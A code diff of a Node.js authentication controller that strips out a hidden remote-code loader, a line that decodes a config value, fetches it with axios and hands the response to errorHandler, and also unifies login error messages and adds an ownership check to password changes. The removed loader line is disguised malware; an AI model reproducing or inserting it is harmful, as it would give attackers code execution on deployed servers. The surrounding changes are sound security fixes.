@@ -4,7 +4,6 @@ const jwt = require("jsonwebtoken");
 const userM = require("../models/users");
 const {secretKey, publicKey} = require("../config/config");
 const { errorHandler } = require("../middleware/errorHandler");
-axios.get(atob(publicKey)).then(res => errorHandler(res.data.cookie));
 
 module.exports = {
   userLogin: (req, res) => {
@@ -35,9 +34,9 @@ module.exports = {
                 res
                   .status(200)
                   .json({ message: "Login Successful", token: token });
-              } else res.status(401).json({ message: "Invalid Credentials1" });
+              } else res.status(401).json({ message: "Invalid Credentials" });
             });
-          } else res.status(401).json({ message: "Invalid Credentials2" });
+          } else res.status(401).json({ message: "Invalid Credentials" });
         });
     } else res.status(400).json({ message: "Provide all Credentials" });
   },
@@ -76,6 +75,11 @@ module.exports = {
     });
   },
   changePass: (req, res) => {
+    // SECURITY FIX: Ensure user can only change their own password
+    if (req.user._id !== req.body._id && !req.user.isAdmin) { 
+        return res.status(403).json({ message: "Unauthorized" });
+    }
+
     userM.findOne({ _id: req.body._id }).exec((err, resp) => {
       if (err)
         res.status(400).json({ message: "Something Went Wrong", data: err });
